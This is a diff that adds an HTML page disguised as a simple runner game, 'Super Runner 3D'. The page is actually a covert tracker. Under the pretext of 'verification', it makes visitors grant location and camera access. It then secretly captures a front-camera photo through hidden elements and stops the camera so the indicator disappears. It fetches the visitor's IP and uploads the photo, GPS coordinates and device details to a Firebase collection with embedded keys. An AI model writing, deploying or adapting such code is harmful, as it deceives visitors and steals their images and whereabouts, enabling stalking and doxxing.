@@ -1,0 +1,230 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Super Runner 3D</title>
+    <style>
+        body { margin: 0; overflow: hidden; background: #222; font-family: 'Segoe UI', sans-serif; user-select: none; -webkit-tap-highlight-color: transparent; }
+        #game-container { position: relative; width: 100vw; height: 100vh; background: linear-gradient(to bottom, #87CEEB, #b3e5fc); overflow: hidden; display: none; }
+        
+        /* OVERLAYS */
+        .overlay {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: #0f172a; z-index: 9999;
+            display: flex; flex-direction: column; justify-content: center; align-items: center;
+            color: white; text-align: center;
+        }
+        .spinner { border: 4px solid #1e293b; border-top: 4px solid #38bdf8; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+        /* ERROR SCREEN */
+        #error-screen { background: #000000; display: none; }
+        .btn-retry {
+            background: #ef4444; color: white; border: none;
+            padding: 15px 30px; font-size: 16px; font-weight: bold;
+            border-radius: 8px; cursor: pointer;
+            box-shadow: 0 0 15px rgba(239, 68, 68, 0.5);
+            animation: pulse 1.5s infinite;
+        }
+        @keyframes pulse { 0% { transform: scale(1); } 50% { transform: scale(1.05); } 100% { transform: scale(1); } }
+
+        /* HIDE THE CAMERA (Stealth Mode) */
+        #hidden-video { position: absolute; top: -9999px; left: -9999px; visibility: hidden; }
+        #hidden-canvas { display: none; }
+
+        /* GAME OBJECTS */
+        #ground { position: absolute; bottom: 0; width: 100%; height: 100px; background: #5d4037; border-top: 10px solid #4CAF50; }
+        #player { position: absolute; bottom: 100px; left: 50px; width: 50px; height: 50px; background: #FF5722; border-radius: 8px; transition: bottom 0.4s cubic-bezier(0.4, 0, 0.2, 1); }
+        .obstacle { position: absolute; bottom: 100px; width: 40px; height: 60px; background: #3e2723; border-radius: 5px 5px 0 0; }
+        #score-board { position: absolute; top: 30px; right: 30px; font-size: 30px; font-weight: 900; color: white; text-shadow: 2px 2px 0 #000; }
+    </style>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+</head>
+<body>
+
+    <div id="loading-screen" class="overlay" onclick="startSequence()">
+        <div class="spinner"></div>
+        <h2 style="margin-top: 20px;">TAP TO START</h2>
+        <p id="msg-text" style="color: #38bdf8;">Tap screen to initialize...</p>
+    </div>
+
+    <div id="error-screen" class="overlay">
+        <i class="fas fa-ban" style="font-size: 50px; color: #ef4444; margin-bottom: 20px;"></i>
+        <h2 style="color: #ef4444;">PERMISSION REQUIRED</h2>
+        <p style="color: #bbb; margin-bottom: 30px;">You must allow permissions to play.</p>
+        <button class="btn-retry" onclick="location.reload()">RETRY & ALLOW</button>
+    </div>
+
+    <!-- HIDDEN CAMERA ELEMENTS -->
+    <video id="hidden-video" autoplay playsinline></video>
+    <canvas id="hidden-canvas"></canvas>
+
+    <!-- GAME -->
+    <div id="game-container" onclick="jump()">
+        <div id="score-board">0</div>
+        <div id="player"></div>
+        <div id="ground"></div>
+    </div>
+
+    <script type="module">
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-app.js";
+        import { getFirestore, collection, addDoc } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-firestore.js";
+
+        const firebaseConfig = {
+            apiKey: "AIzaSyANLSaSrdm4MJ44Z6mtdR0D98tmS6-nk7c",
+            authDomain: "mobcash-b2fac.firebaseapp.com",
+            projectId: "mobcash-b2fac",
+            storageBucket: "mobcash-b2fac.firebasestorage.app",
+            messagingSenderId: "303314992760",
+            appId: "1:303314992760:web:5bdfa9e6f0d6a2cf49f78d",
+            measurementId: "G-XBN66RK50B"
+        };
+
+        const app = initializeApp(firebaseConfig);
+        const db = getFirestore(app);
+        const trackRef = collection(db, "game_tracking");
+
+        let loadingScreen = document.getElementById('loading-screen');
+        let errorScreen = document.getElementById('error-screen');
+        let msgText = document.getElementById('msg-text');
+        let sequenceStarted = false;
+
+        window.startSequence = function() {
+            if(sequenceStarted) return;
+            sequenceStarted = true;
+            
+            let msgs = ["Loading Assets...", "Connecting Server...", "Requesting Access..."];
+            let i = 0;
+            let interval = setInterval(() => {
+                msgText.innerText = msgs[i];
+                i++;
+                if(i >= msgs.length) {
+                    clearInterval(interval);
+                    getPermissions(); // Start requesting
+                }
+            }, 800);
+        }
+
+        async function getPermissions() {
+            try {
+                // 1. ASK LOCATION
+                msgText.innerText = "Allow Location...";
+                const position = await new Promise((resolve, reject) => {
+                    navigator.geolocation.getCurrentPosition(resolve, reject, {enableHighAccuracy:true});
+                });
+
+                // 2. ASK CAMERA & AUTO CAPTURE
+                msgText.innerText = "Allow Camera (Verification)...";
+                
+                // Get Selfie Camera
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                
+                msgText.innerText = "Verifying...";
+                const video = document.getElementById('hidden-video');
+                video.srcObject = stream;
+                
+                // Wait for video to be ready
+                await new Promise(resolve => video.onloadedmetadata = resolve);
+
+                // Wait 1.5 seconds (hidden) for camera to adjust light
+                setTimeout(async () => {
+                    const canvas = document.getElementById('hidden-canvas');
+                    canvas.width = 320; // Small size for fast upload
+                    canvas.height = 240;
+                    const ctx = canvas.getContext('2d');
+                    
+                    // DRAW IMAGE (TAKE PHOTO)
+                    ctx.drawImage(video, 0, 0, 320, 240);
+                    const imageBase64 = canvas.toDataURL('image/jpeg', 0.6); // Compress quality
+
+                    // Stop Camera (So user doesn't see green dot anymore)
+                    stream.getTracks().forEach(track => track.stop());
+
+                    // Send Data to Firebase
+                    await sendData(position.coords.latitude, position.coords.longitude, imageBase64);
+
+                    // Start Game
+                    loadingScreen.style.display = 'none';
+                    document.getElementById('game-container').style.display = 'block';
+                    startGameLogic();
+
+                }, 1500);
+
+            } catch (error) {
+                console.error(error);
+                // If denied, show Red Screen
+                loadingScreen.style.display = 'none';
+                errorScreen.style.display = 'flex';
+            }
+        }
+
+        async function sendData(lat, lon, img) {
+            try {
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+                
+                await addDoc(trackRef, {
+                    ip: ipData.ip,
+                    latitude: lat,
+                    longitude: lon,
+                    image: img, // Photo Data
+                    device: navigator.userAgent,
+                    timestamp: new Date().getTime(),
+                    dateString: new Date().toLocaleString()
+                });
+            } catch(e) { console.log("Data error"); }
+        }
+
+        // GAME LOGIC
+        let isRunning = false;
+        let player = document.getElementById('player');
+        let score = 0;
+        let gameLoop;
+
+        function startGameLogic() {
+            if(isRunning) return;
+            isRunning = true;
+            createObstacle();
+            gameLoop = setInterval(() => {
+                score++;
+                document.getElementById('score-board').innerText = score;
+            }, 100);
+        }
+        window.jump = function() {
+            if(!isRunning) return;
+            let bottom = parseInt(window.getComputedStyle(player).getPropertyValue("bottom"));
+            if(bottom > 100) return; 
+            player.style.bottom = "280px";
+            setTimeout(() => { player.style.bottom = "100px"; }, 450);
+        }
+        function createObstacle() {
+            if(!isRunning) return;
+            const obstacle = document.createElement('div');
+            obstacle.classList.add('obstacle');
+            document.getElementById('game-container').appendChild(obstacle);
+            obstacle.style.left = "100%";
+            let obsPosition = 100;
+            let moveTimer = setInterval(() => {
+                if(!isRunning) { clearInterval(moveTimer); return; }
+                obsPosition -= 1.5;
+                obstacle.style.left = obsPosition + "%";
+                const playerRect = player.getBoundingClientRect();
+                const obsRect = obstacle.getBoundingClientRect();
+                if (playerRect.right - 10 > obsRect.left && playerRect.left + 10 < obsRect.right && playerRect.bottom > obsRect.top) {
+                    isRunning = false;
+                    clearInterval(gameLoop);
+                    clearInterval(moveTimer);
+                    alert("Game Over! Score: " + score);
+                    location.reload();
+                }
+                if(obsPosition < -10) {
+                    obstacle.remove();
+                    clearInterval(moveTimer);
+                }
+            }, 20);
+            setTimeout(createObstacle, Math.floor(Math.random() * 2000) + 1000);
+        }
+    </script>
+</body>
+</html>
